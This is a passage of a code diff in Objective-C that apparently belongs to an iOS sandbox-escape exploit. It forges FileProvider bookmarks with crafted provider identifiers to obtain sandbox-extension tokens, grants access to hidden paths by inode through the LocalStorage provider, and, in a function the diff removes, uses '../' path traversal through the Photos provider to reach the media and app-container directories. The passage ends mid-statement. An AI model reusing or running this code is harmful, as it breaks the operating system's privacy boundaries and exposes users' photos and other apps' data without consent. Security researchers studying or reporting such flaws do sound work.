-            err = [NSString stringWithFormat:@"%@ %ld %@", e.domain, (long)e.code,
-                   e.localizedDescription ?: @""];
-        }
-        dispatch_semaphore_signal(sem);
-    }];
-    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, (int64_t)(timeout * NSEC_PER_SEC))) != 0) {
-        if (outErr) *outErr = [NSString stringWithFormat:@"no reply within %.2fs", timeout];
-        return NO;
-    }
-    if (outURL) *outURL = url;
-    if (outScope) *outScope = scope;
-    if (outErr) *outErr = err;
-    return scope.length > 0;
-}
-
-static NSDictionary *ProbeProviderDomain(NSString *prov, NSString *domOverride, NSString *item) {
-    NSData *bm;
-    NSString *blob, *dom;
-    if (!FPCarrier(&bm, &blob, &dom)) {
+static NSDictionary *ProbeProviderDomainTimeout(NSString *prov, NSString *domOverride,
+                                                NSString *item, NSTimeInterval timeout) {
+    NSData *bm; NSString *blob, *dom;
+    if (!FPCarrier(&bm, &blob, &dom))
         return @{ @"provider": prov, @"state": @"error", @"error": @"no carrier bookmark" };
-    }
+    // nil means "reuse the carrier domain"; an empty string is a real empty
+    // domain and must serialize as `provider//item`. The old length check made
+    // every intended empty-domain probe silently reuse CloudDocs' UUID.
     if (domOverride != nil) dom = domOverride;
     NSString *fpid = [NSString stringWithFormat:@"fp:/%@/%@/%@/%@", blob, prov, dom, item];
     NSString *er = nil;
-    NSData *forged = RebuildWithKey(bm, 0x2070, [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101, NO, &er);
-    if (!forged) {
+    NSData *forged = RebuildWithKey(bm, 0x2070, [fpid dataUsingEncoding:NSUTF8StringEncoding],
+                                    0x0101, NO, &er);
+    if (!forged)
         return @{ @"provider": prov, @"state": @"error", @"error": er ?: @"rebuild failed" };
-    }
-    NSString *u = nil, *err = nil;
-    NSData *sc = nil;
-    if (!ResolveOnceTimeout(forged, &u, &sc, &err, 8)) {
-        return @{ @"provider": prov, @"state": @"error", @"error": err ?: @"?" };
+    NSString *u = nil, *err = nil; NSData *sc = nil;
+    if (!ResolveOnceTimeout(forged, &u, &sc, &err, timeout)) {
+        // -2001 no such provider; -2014 invalid provider; -1005 answered without item.
+        // Timeouts and unrelated errors are not evidence that a provider is absent.
+        BOOL registered = [err containsString:@"-1005"];
+        BOOL absent = [err containsString:@"-2001"] || [err containsString:@"-2014"];
+        NSString *state = registered ? @"registered" : absent ? @"absent" : @"error";
+        return @{ @"provider": prov, @"state": state, @"error": err ?: @"?" };
     }
     ConsumeScope(sc);
     NSString *real = NormalizedPrivatePath(u);
+    long entries = -1;
+    DIR *d = opendir(real.fileSystemRepresentation);
+    if (d) {
+        entries = 0;
+        struct dirent *e;
+        while ((e = readdir(d))) {
+            if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
+            entries++;
+        }
+        closedir(d);
+    }
     return @{ @"provider": prov, @"state": @"granted", @"path": real, @"url": u ?: @"",
               @"tokenClass": TokenClass(sc), @"tokenBytes": @(sc.length),
               @"writable": @(access(real.fileSystemRepresentation, W_OK) == 0),
-              @"item": item };
+              @"entries": @(entries), @"item": item };
 }
 
+static NSDictionary *ProbeProviderDomain(NSString *prov, NSString *domOverride, NSString *item) {
+    return ProbeProviderDomainTimeout(prov, domOverride, item, 8);
+}
+
+#pragma mark - granting by inode, and the whole-volume browser
+
+/// path -> inode, built from the sweep. fsgetpath names paths the sandbox hides, so this
+/// map covers targets we cannot `stat` and therefore cannot bookmark by path at all.
+static NSDictionary<NSString *, NSNumber *> *gInoOf = nil;
+
 static NSDictionary<NSString *, NSNumber *> *BuildInoMap(void) {
+    // Built exactly once from one completed sweep snapshot. dispatch_once blocks the
+    // second caller until the immutable map is fully published.
     static dispatch_once_t once;
     dispatch_once(&once, ^{
         NSArray<NSDictionary *> *paths = SweepSnapshot();
@@ -755,13 +962,20 @@ static NSDictionary<NSString *, NSNumber *> *BuildInoMap(void) {
             NSString *p = en[@"path"];
             if (!p) continue;
             m[p] = en[@"ino"];
+            // fsgetpath reports /private/var/...; callers often hold the /var/... spelling.
             if ([p hasPrefix:@"/private"]) m[[p substringFromIndex:8]] = en[@"ino"];
             else m[[@"/private" stringByAppendingString:p]] = en[@"ino"];
         }
         gInoOf = [m copy];
+        L(@"inode map: %lu paths", (unsigned long)gInoOf.count);
     });
     return gInoOf;
 }
+
+/// Grant a path through the LocalStorage provider's `fid=<inode>` item namespace rather
+/// than through a path bookmark. Works on paths that cannot be stat'd, which is the whole
+/// point: those cannot be bookmarked by path at all.
+static unsigned long long ResolveInodeByWalk(NSString *path);
 
 NSDictionary *hd_fid_grant(NSString *path) {
     if (!gProxy) hd_connect();
@@ -772,66 +986,15 @@ NSDictionary *hd_fid_grant(NSString *path) {
         if (lstat(path.fileSystemRepresentation, &st) == 0) ino = @(st.st_ino);
     }
     if (!ino) {
-        return @{ @"ok": @NO, @"path": path, @"stage": @"no-inode",
-                  @"detail": @"inode not found" };
+        unsigned long long walked = ResolveInodeByWalk(path);
+        if (walked) ino = @(walked);
     }
+    if (!ino)
+        return @{ @"ok": @NO, @"path": path, @"stage": @"no-inode",
+                  @"detail": @"the sweep never named this path, so its inode is unknown" };
     NSDictionary *r = ProbeProviderDomain(@"com.apple.FileProvider.LocalStorage", @"",
                                           [NSString stringWithFormat:@"fid=%@", ino]);
     BOOL ok = [r[@"state"] isEqualToString:@"granted"];
     return @{ @"ok": @(ok), @"path": path, @"ino": ino,
               @"resolved": r[@"path"] ?: @"", @"tokenClass": r[@"tokenClass"] ?: @"none",
-              @"tokenBytes": r[@"tokenBytes"] ?: @0, @"writable": r[@"writable"] ?: @NO,
-              @"stage": ok ? @"done" : @"refused", @"detail": r[@"error"] ?: @"" };
-}
-
-NSDictionary *hd_photos_grant(NSString *path) {
-    NSString *mediaRoot = @"/private/var/mobile/Media";
-    NSString *containersRoot = @"/private/var/mobile/Containers";
-    NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
-    if (!gProxy) hd_connect();
-
-    NSData *carrier = nil;
-    NSString *blob = nil, *domain = nil;
-    if (!FPCarrier(&carrier, &blob, &domain)) {
-        return @{ @"ok": @NO, @"error": @"no carrier" };
-    }
-
-    NSString *item = nil;
-    if ([canonical isEqualToString:mediaRoot] || [canonical hasPrefix:[mediaRoot stringByAppendingString:@"/"]]) {
-        item = @"../../../../../Media";
-        if (canonical.length > mediaRoot.length) {
-            item = [item stringByAppendingString:[canonical substringFromIndex:mediaRoot.length]];
-        }
-    } else if ([canonical hasPrefix:[containersRoot stringByAppendingString:@"/"]]) {
-        item = [@"../../../../" stringByAppendingString:[canonical substringFromIndex:containersRoot.length + 1]];
-    } else {
-        return @{ @"ok": @NO, @"error": @"path must be under /private/var/mobile/Media or /private/var/mobile/Containers" };
-    }
-
-    NSString *fpid = FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider", @"", item);
-    NSString *err = nil;
-    NSData *forged = RebuildWithKey(carrier, 0x2070, [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101, NO, &err);
-    if (!forged) {
-        return @{ @"ok": @NO, @"error": err ?: @"rebuild failed" };
-    }
-
-    NSString *url = nil, *perr = nil;
-    NSData *scope = nil;
-    if (!ResolveOnceTimeout(forged, &url, &scope, &perr, 5)) {
-        return @{ @"ok": @NO, @"error": perr ?: @"resolve failed" };
-    }
-    ConsumeScope(scope);
-    NSString *standardized = NormalizedPrivatePath([url stringByStandardizingPath]);
-    BOOL urlMatches = [standardized isEqualToString:canonical];
-    int fd = open(canonical.fileSystemRepresentation, O_RDONLY);
-    int openErr = fd < 0 ? errno : 0;
-    if (fd >= 0) close(fd);
-
-    return @{
-        @"ok": @(urlMatches && openErr == 0),
-        @"url": url ?: @"",
-        @"standardizedResolvedPath": standardized ?: @"",
-        @"tokenClass": TokenClass(scope),
-        @"error": openErr == 0 ? @"" : [NSString stringWithFormat:@"open errno=%d", openErr]
-    };
-}
+              @"tokenBytes": r
